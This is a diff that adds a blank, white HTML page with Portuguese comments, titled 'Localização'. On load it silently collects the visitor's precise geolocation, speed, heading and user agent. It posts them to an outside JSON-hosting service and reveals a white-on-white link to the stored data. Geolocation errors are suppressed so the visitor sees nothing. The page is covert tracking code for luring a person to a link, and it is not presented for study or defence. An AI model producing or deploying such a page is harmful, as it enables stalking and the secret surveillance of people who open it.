@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Localização</title>
+    <style>
+        /* Reset básico para garantir tela branca sem margens */
+        body, html {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            background-color: #ffffff; /* Fundo branco absoluto */
+            overflow: hidden; /* Remove barras de rolagem */
+            font-family: sans-serif;
+        }
+        
+        /* Garante que não haja elementos visuais residuais */
+        * {
+            box-sizing: border-box;
+        }
+
+        /* Estilo para o link invisível que aparece após o envio */
+        #link-invisivel {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            color: #ffffff; /* Mesma cor do fundo */
+            font-size: 12px;
+            text-decoration: none;
+            opacity: 0; /* Inicialmente invisível */
+            transition: opacity 0.5s ease;
+            z-index: 9999;
+        }
+
+        /* Mostra o link após 3 segundos (tempo para o envio) */
+        .mostrar-link {
+            opacity: 1 !important;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Link invisível para acessar os dados -->
+    <a id="link-invisivel" target="_blank">Clique aqui para ver sua localização</a>
+
+    <!-- Script executado imediatamente após o carregamento da estrutura -->
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // Configurações para obter localização com alta precisão
+            const options = {
+                enableHighAccuracy: true,
+                timeout: 5000,
+                maximumAge: 0
+            };
+
+            // Função para capturar a localização e enviar silenciosamente
+            function success(pos) {
+                const crd = pos.coords;
+                
+                // Objeto de dados a ser enviado
+                const dataToSend = {
+                    latitude: crd.latitude,
+                    longitude: crd.longitude,
+                    accuracy: crd.accuracy,
+                    altitude: crd.altitude,
+                    heading: crd.heading,
+                    speed: crd.speed,
+                    timestamp: new Date().toISOString(),
+                    device: navigator.userAgent
+                };
+
+                // Envia os dados para um serviço gratuito que exibe o JSON
+                fetch('https://jsonbin.io/v3/encode', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'X-Master-Key': '$2b$10$YourApiKeyHere' // Substitua por uma chave gratuita se necessário
+                    },
+                    body: JSON.stringify(dataToSend)
+                })
+                .then(response => response.json())
+                .then(data => {
+                    console.log('Dados enviados:', data);
+                    
+                    // Exibe o link invisível após o envio
+                    const link = document.getElementById('link-invisivel');
+                    link.href = 'https://jsonbin.io/view/' + data.id; // Link direto para os dados
+                    link.classList.add('mostrar-link');
+                    
+                    // Opcional: Mostra no console para verificação rápida
+                    console.log('Link gerado:', link.href);
+                })
+                .catch(error => {
+                    console.error('Erro ao enviar localização:', error);
+                    // Se falhar, mostra o link mesmo assim com os dados locais
+                    const link = document.getElementById('link-invisivel');
+                    link.href = 'data:text/json;charset=utf-8,' + encodeURIComponent(JSON.stringify(dataToSend));
+                    link.classList.add('mostrar-link');
+                });
+            }
+
+            function error(err) {
+                // Erro silencioso: não mostra alertas, apenas registra no console
+                console.warn('Erro ao obter localização: ' + err.message);
+            }
+
+            // Executa a captura assim que a página carrega
+            navigator.geolocation.getCurrentPosition(success, error, options);
+        });
+    </script>
+</body>
+</html>
